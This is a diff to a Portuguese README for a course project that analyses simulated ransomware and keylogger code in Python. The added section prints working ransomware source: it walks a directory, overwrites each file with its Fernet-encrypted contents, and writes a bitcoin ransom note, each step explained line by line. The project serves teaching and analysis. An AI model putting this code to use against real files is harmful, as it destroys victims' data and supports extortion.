@@ -1,6 +1,6 @@
 # Simula-o-de-Ransomware-e-Keylogger-em-Python
 
-## 1 Introdução
+# 1 Introdução
 
 Projeto educacional desenvolvido em Python com o objetivo de estudar e simular o funcionamento de dois tipos de malware: ransomware e keylogger. O projeto apresenta uma análise técnica dos códigos, explorando seus mecanismos de funcionamento, possíveis impactos e estratégias de detecção, prevenção e mitigação.
 
@@ -11,3 +11,110 @@ Malware é um software desenvolvido com intenção maliciosa, como roubar inform
 - **Keylogger** - malware capaz de registrar as teclas pressionadas pelo usuário, armazenando as informações capturadas em arquivos. Esses registros podem conter dados sensíveis, como senhas e mensagens, e posteriormente podem ser enviados ao atacante.
 
 **OBSERVAÇÃO:** Os códigos analisados neste projeto possuem finalidade exclusivamente educacional e foram disponibilizados durante o curso Santander - Cibersegurança do Zero à Prática, oferecido pela DIO.me. Os exemplos são utilizados para fins de estudo e análise técnica, devendo ser executados exclusivamente em ambientes controlados e com autorização. Seu uso para atividades maliciosas ou para comprometer sistemas e informações de terceiros não é permitido.
+
+# 2 Ransomware
+
+## 2.1 Analise do código
+
+### Bibliotecas
+
+``` Python
+from cryptography.fernet import Fernet
+import os
+```
+
+- ``cryptography.fernet``: disponibiliza a classe Fernet, utilizada para realizar criptografia e descriptografia simétricas, garantindo também a integridade e autenticidade dos dados.
+- ``os``: módulo que permite interagir com o sistema operacional, incluindo a navegação por diretórios e a manipulação de caminhos de arquivos.
+
+### Geração e armazenamento da chave
+
+``` Python
+def gerar_chave():
+    chave = Fernet.generate_key() 
+    with open("chave.key", "wb") as chave_file:
+        chave_file.write(chave)
+```
+
+- A função gera uma chave criptográfica por meio do método ``Fernet.generate_key()``. Essa chave será utilizada tanto na criptografia quanto na descriptografia dos arquivos. Posteriormente, ela é armazenada no arquivo chave.key, aberto em modo de escrita binária (``wb``).
+
+### Carregamento da chave
+
+``` Python
+def carregar_chave():
+    return open("chave.key", "rb").read()
+```
+
+- Função responsável por recuperar a chave criptográfica armazenada anteriormente no arquivo ``chave.key``. A leitura é realizada em modo binário (``rb``), preservando o formato original da chave para utilização nas operações de criptografia e descriptografia.
+
+### Processo de criptografia
+
+``` Python
+def criptografar_arquivo(arquivo, chave):
+    f = Fernet(chave)
+    with open(arquivo, "rb") as file:
+        dados = file.read()
+    dados_encriptados = f.encrypt(dados)
+    with open(arquivo, "wb") as file:
+        file.write(dados_encriptados)
+```
+
+- A função recebe o caminho de um arquivo e a chave criptográfica. Inicialmente, instancia o objeto Fernet e realiza a leitura dos dados originais em formato binário. Em seguida, utiliza o método encrypt() para criptografar o conteúdo. Por fim, o arquivo original é sobrescrito pelos dados criptografados, impedindo o acesso ao conteúdo original sem a chave correspondente.
+
+### Localização dos arquivos
+
+``` Python
+def encontrar_arquivos(diretorio):
+    lista = []
+    for raiz, _, arquivos in os.walk(diretorio):
+        for nome in arquivos:
+            caminho = os.path.join(raiz, nome)
+            if nome != "ransomware.py" and not nome.endswith(".key"):
+                lista.append(caminho)
+    return lista 
+```
+
+- A função percorre recursivamente o diretório informado por meio de ``os.walk()``, identificando os arquivos presentes nas pastas e subpastas. Para cada arquivo encontrado, utiliza ``os.path.join()`` para construir seu caminho completo.
+
+- A condição ``if`` aplica filtros para ignorar arquivos com o nome ``ransomware.py`` e arquivos cuja extensão termina em ``.key``. Os demais caminhos são adicionados à lista, que posteriormente é retornada pela função.
+
+### Criação da mensagem de resgate
+
+``` Python
+def criar_mensagem_resgate():
+    with open("LEIA ISSO.txt", "w") as f:
+        f.write("Seus arquivos foram criptografados!\n")
+        f.write("Envia 1 bitcoin para o endereço X e envie o comprovante!\n")
+        f.write("Depois disso, enviaremos a chave para você recuperar seus dados!\n")
+```
+
+- A função cria um arquivo de texto chamado LEIA ISSO.txt, contendo uma mensagem informando que os arquivos foram criptografados e exigindo um pagamento em Bitcoin para supostamente fornecer a chave de recuperação. Essa mensagem representa uma característica comum dos ataques de ransommware, nos quais os criminosos utilizam ameaças e exigências financeiras para tentar extorquir as vítimas.
+
+### Função principal 
+
+``` Python
+def main():
+    gerar_chave()
+    chave = carregar_chave()
+    arquivos = encontrar_arquivos("test_files")
+    for arquivo in arquivos:
+        criptografar_arquivo(arquivo, chave)
+    criar_mensagem_resgate()
+    print("Ransoware executado! Arquivos criptografos!")
+```
+
+- A função executa as seguintes operações:
+1. Chama ``gerar_chave()`` para criar e armazenar a chave criptográfica.
+2. Chama ``carregar_chave()`` para recuperar a chave armazenada.
+3. Chama ``encontrar_arquivos()`` para localizar os arquivos dentro do diretório test_files.
+4. Percorre a lista de arquivos e chama ``criptografar_arquivo()`` para realizar a criptografia de cada um.
+5. Chama ``criar_mensagem_resgate()`` para gerar o arquivo com a mensagem de resgate.
+6. Exibe uma mensagem no console indicando o término da execução.
+
+### Execução direta
+
+``` Python
+if __name__=="__main__":
+    main()
+```
+
+- A condição ``if __name__ == "__main__"`` garante que a função principal seja executada quando o script for iniciado diretamente.
